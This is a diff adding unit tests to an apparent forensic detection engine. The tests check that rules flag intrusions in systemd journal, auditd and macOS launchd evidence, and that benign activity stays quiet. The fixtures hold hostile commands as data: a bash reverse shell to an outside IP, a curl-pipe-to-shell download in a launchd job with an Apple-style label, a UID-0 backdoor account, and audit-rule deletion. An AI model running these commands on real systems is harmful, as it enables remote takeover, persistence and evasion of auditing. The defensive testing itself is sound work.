@@ -4,6 +4,8 @@ import unittest
 from pathlib import Path
 
 sys.path[:0] = [str(Path(__file__).resolve().parent), str(Path(__file__).resolve().parents[1]), str(Path(__file__).resolve().parents[1] / "fixtures")]
+import auditfix as AF  # noqa: E402
+import journalfix as JF  # noqa: E402
 import linuxfix as F  # noqa: E402
 import test_engine_documents as _td  # noqa: E402
 from argus_core.engine.report import verify_report  # noqa: E402
@@ -86,6 +88,83 @@ class Linux(_td.Documents):
         self.assertTrue(all(f["explanation"]["catalogued"] for f in rep["findings"] if f["rule"]))
         kinds = [e["kind"] for e in rep["timeline"]]
         self.assertEqual((kinds.count("linux.boot"), kinds.count("linux.login"), kinds.count("linux.failed_login")), (1, 3, 6))
+
+    def test_systemd_journal(self):
+        es = [(JF.us(2026, 11, 30, 3, 0, i), JF.sshd(f"Failed password for invalid user u{i} from 93.184.216.34 port {4000 + i} ssh2")) for i in range(6)]
+        es += [(JF.us(2026, 11, 30, 3, 1), JF.sshd("Accepted password for deploy from 93.184.216.34 port 4100 ssh2")),
+               (JF.us(2026, 11, 30, 3, 2), {"MESSAGE": "deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/sbin/useradd -o -u 0 svc",
+                                            "SYSLOG_IDENTIFIER": "sudo", "_COMM": "sudo"}),
+               (JF.us(2026, 11, 30, 3, 3), {"MESSAGE": "new user: name=svc, UID=0, GID=0", "SYSLOG_IDENTIFIER": "useradd"}),
+               (JF.us(2026, 11, 30, 3, 4), {"MESSAGE": "connected", "_EXE": "/dev/shm/.k", "_COMM": ".k", "_CMDLINE": "bash -i >& /dev/tcp/93.184.216.34/443 0>&1"})]
+        ts, rep = self._go(JF.build(es, compression="lz4"))
+        self.assertEqual(ts["e0.classify"]["result"]["result"]["output"]["evidence_type"], "linux_journal")
+        rules = sorted(f["rule"] for f in rep["findings"] if f["rule"])
+        self.assertEqual(rules, ["journal_command_pattern", "journal_command_pattern", "journal_exec_writable_dir", "journal_ssh_failed_burst",
+                                 "journal_ssh_success_after_failures", "journal_user_created"])
+        ok = next(f for f in rep["findings"] if f["rule"] == "journal_ssh_success_after_failures")
+        self.assertEqual((ok["severity"], ok["basis"][0]["locator"]), ("high", "entry seqnums 1-7"))
+        rs = next(f for f in rep["findings"] if f["rule"] == "journal_command_pattern" and f["severity"] == "high")
+        self.assertIn("reverse_shell", rs["title"])
+        self.assertTrue(all(f["explanation"]["catalogued"] for f in rep["findings"] if f["rule"]))
+        kinds = [e["kind"] for e in rep["timeline"]]
+        self.assertEqual((kinds.count("linux.journal_ssh_login"), kinds.count("linux.journal_sudo"), kinds.count("linux.journal_user_created")), (1, 1, 1))
+        login = next(e for e in rep["timeline"] if e["kind"] == "linux.journal_ssh_login")
+        self.assertEqual(login["when_utc"][:19], "2026-11-30T03:01:00")
+
+    def test_systemd_journal_ordinary_activity_is_quiet(self):
+        es = [(JF.us(2026, 11, 30, 8, i), {"MESSAGE": f"Started Session {i} of User alice.", "SYSLOG_IDENTIFIER": "systemd", "_EXE": "/usr/lib/systemd/systemd",
+                                           "_CMDLINE": "/sbin/init splash"}) for i in range(5)]
+        es += [(JF.us(2026, 11, 30, 9), JF.sshd("Accepted publickey for alice from 10.0.0.8 port 50000 ssh2")),
+               (JF.us(2026, 11, 30, 9, 1), JF.sshd("Failed password for alice from 10.0.0.8 port 50001 ssh2"))]
+        ts, rep = self._go(JF.build(es, compression="xz"))
+        self.assertEqual([f for f in rep["findings"] if f["rule"]], [])
+        self.assertTrue(any("seals (FSS) are not verified" in x for x in rep["limitations"]))
+
+    def test_auditd_log(self):
+        t = 1764500000
+        lines = [AF.user(f"{t + i}.000", 10 + i, "USER_AUTH", "root", "93.184.216.34", "failed") for i in range(6)]
+        lines += [AF.user(f"{t + 10}.000", 30, "USER_LOGIN", "deploy", "93.184.216.34", "success", op="login", terminal="sshd"),
+                  AF.syscall_exec(f"{t + 20}.000", 40, "/tmp/.k/kit", ["/tmp/.k/kit", "--start"]),
+                  AF.syscall_exec(f"{t + 21}.000", 41, "/usr/bin/bash", ["bash", "-c", "bash -i >& /dev/tcp/93.184.216.34/443 0>&1"]),
+                  AF.user(f"{t + 22}.000", 42, "ADD_USER", "svc", "?", "success", exe="/usr/sbin/useradd", op="adding user", terminal="pts/0"),
+                  AF.syscall_exec(f"{t + 23}.000", 43, "/usr/sbin/auditctl", ["auditctl", "-D"], uid="0"),
+                  AF.config_change(f"{t + 23}.500", 44, 'op=remove_rule key="exec" list=4 res=1')]
+        ts, rep = self._go(AF.log(*lines))
+        self.assertEqual(ts["e0.classify"]["result"]["result"]["output"]["evidence_type"], "linux_audit_log")
+        rules = sorted(f["rule"] for f in rep["findings"] if f["rule"])
+        self.assertEqual(rules, ["auditd_account_change", "auditd_audit_tampering", "auditd_command_pattern", "auditd_exec_writable_dir",
+                                 "auditd_failed_login_burst", "auditd_login_after_failures"])
+        tam = next(f for f in rep["findings"] if f["rule"] == "auditd_audit_tampering")
+        self.assertEqual((tam["severity"], tam["basis"][0]["locator"]), ("high", "line 19 (audit serial 43)"))
+        self.assertTrue(all(f["explanation"]["catalogued"] for f in rep["findings"] if f["rule"]))
+        kinds = [e["kind"] for e in rep["timeline"]]
+        self.assertEqual((kinds.count("linux.audit_login"), kinds.count("linux.audit_account_change"), kinds.count("linux.audit_tampering")), (1, 1, 2))
+
+    def test_auditd_ordinary_log_is_quiet(self):
+        t = 1764500000
+        lines = [AF.user(f"{t}.000", 1, "USER_LOGIN", "alice", "10.0.0.8", "success", op="login", terminal="sshd"),
+                 AF.syscall_exec(f"{t + 1}.000", 2, "/usr/bin/ls", ["ls", "-la"]), AF.user_cmd(f"{t + 2}.000", 3, "/usr/bin/apt update")]
+        ts, rep = self._go(AF.log(*lines))
+        self.assertEqual([f for f in rep["findings"] if f["rule"]], [])
+
+    def test_macos_launchd_job(self):
+        import plistlib
+        job = {"Label": "com.apple.softwareupdated.helper", "ProgramArguments": ["/bin/zsh", "-c", "curl -fsSL http://93.184.216.34/i?t=SECRET | zsh"],
+               "RunAtLoad": True, "KeepAlive": True}
+        ts, rep = self._go(plistlib.dumps(job, fmt=plistlib.FMT_BINARY))
+        self.assertEqual(ts["e0.classify"]["result"]["result"]["output"]["evidence_type"], "macos_plist")
+        self.assertEqual(sorted(f["rule"] for f in rep["findings"] if f["rule"]),
+                         ["launchd_apple_label_mimic", "launchd_command_pattern", "launchd_inline_interpreter"])
+        self.assertEqual(rep["findings"][0]["basis"][0]["locator"], "Label com.apple.softwareupdated.helper")
+        self.assertTrue(all(f["explanation"]["catalogued"] for f in rep["findings"] if f["rule"]))
+        self.assertNotIn("SECRET", repr(rep))
+
+    def test_macos_ordinary_plists_are_quiet(self):
+        import plistlib
+        for doc in ({"Label": "com.vendor.agent", "ProgramArguments": ["/Applications/Vendor.app/Contents/MacOS/agent"], "RunAtLoad": True},
+                    {"CFBundleIdentifier": "com.vendor.app", "CFBundleName": "Vendor"}):
+            ts, rep = self._go(plistlib.dumps(doc))
+            self.assertEqual([f for f in rep["findings"] if f["rule"]], [])
 
     def test_network_connections_snapshot(self):
         import json
